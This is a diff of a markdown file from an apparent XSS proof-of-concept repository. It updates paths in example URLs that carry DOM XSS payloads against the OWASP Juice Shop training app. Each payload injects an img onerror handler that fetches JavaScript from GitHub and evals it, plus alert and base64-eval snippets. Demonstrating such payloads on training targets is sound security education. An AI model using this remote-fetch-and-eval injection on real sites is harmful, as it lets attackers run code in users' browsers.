@@ -29,7 +29,7 @@ alert('DOMAIN: '.concat(document.domain).concat('\nORIGIN: ').concat(window.orig
 
 * *(live example - OWASP Juice Shop - DOM XSS)*
 
-    https://preview.owasp-juice.shop/#/search?q=%3Cimg%20src%20onerror%3D%22fetch('%2F%2Fraw.githubusercontent.com%2Flighthouseitsecurity%2FweaponizedXSS%2Frefs%2Fheads%2Fmain%2Fbasic%2FsimplePoC%2FsimpleStd.js').then(function(r)%7Breturn%20r.text().then(function(t)%7Breturn%20eval(t);%7D)%7D);%22%3E
+    https://preview.owasp-juice.shop/#/search?q=%3Cimg%20src%20onerror%3D%22fetch('%2F%2Fraw.githubusercontent.com%2Flighthouseitsecurity%2FweaponizedXSS%2Frefs%2Fheads%2Fmain%2F01_basic%2F01_simplePoC%2FsimpleStd.js').then(function(r)%7Breturn%20r.text().then(function(t)%7Breturn%20eval(t);%7D)%7D);%22%3E
 
 ## `simpleDec.js`
 
@@ -42,7 +42,7 @@ alert(String.fromCharCode(68,79,77,65,73,78,58,32).concat(document.domain).conca
 
 * *(live example - OWASP Juice Shop - DOM XSS)*
 
-    https://preview.owasp-juice.shop/#/search?q=%3Cimg%20src%20onerror%3D%22fetch('%2F%2Fraw.githubusercontent.com%2Flighthouseitsecurity%2FweaponizedXSS%2Frefs%2Fheads%2Fmain%2Fbasic%2FsimplePoC%2FsimpleDec.js').then(function(r)%7Breturn%20r.text().then(function(t)%7Breturn%20eval(t);%7D)%7D);%22%3E
+    https://preview.owasp-juice.shop/#/search?q=%3Cimg%20src%20onerror%3D%22fetch('%2F%2Fraw.githubusercontent.com%2Flighthouseitsecurity%2FweaponizedXSS%2Frefs%2Fheads%2Fmain%2F01_basic%2F01_simplePoC%2FsimpleDec.js').then(function(r)%7Breturn%20r.text().then(function(t)%7Breturn%20eval(t);%7D)%7D);%22%3E
 
 ## `simpleB64.js`
 
@@ -57,7 +57,7 @@ eval(atob('YWxlcnQoJ0RPTUFJTjogJy5jb25jYXQoZG9jdW1lbnQuZG9tYWluKS5jb25jYXQoJ1xuT
 
 * *(live example - OWASP Juice Shop - DOM XSS)*
 
-    https://preview.owasp-juice.shop/#/search?q=%3Cimg%20src%20onerror%3D%22fetch('%2F%2Fraw.githubusercontent.com%2Flighthouseitsecurity%2FweaponizedXSS%2Frefs%2Fheads%2Fmain%2Fbasic%2FsimplePoC%2FsimpleB64.js').then(function(r)%7Breturn%20r.text().then(function(t)%7Breturn%20eval(t);%7D)%7D);%22%3E
+    https://preview.owasp-juice.shop/#/search?q=%3Cimg%20src%20onerror%3D%22fetch('%2F%2Fraw.githubusercontent.com%2Flighthouseitsecurity%2FweaponizedXSS%2Frefs%2Fheads%2Fmain%2F01_basic%2F01_simplePoC%2FsimpleB64.js').then(function(r)%7Breturn%20r.text().then(function(t)%7Breturn%20eval(t);%7D)%7D);%22%3E
 
 ## References
 
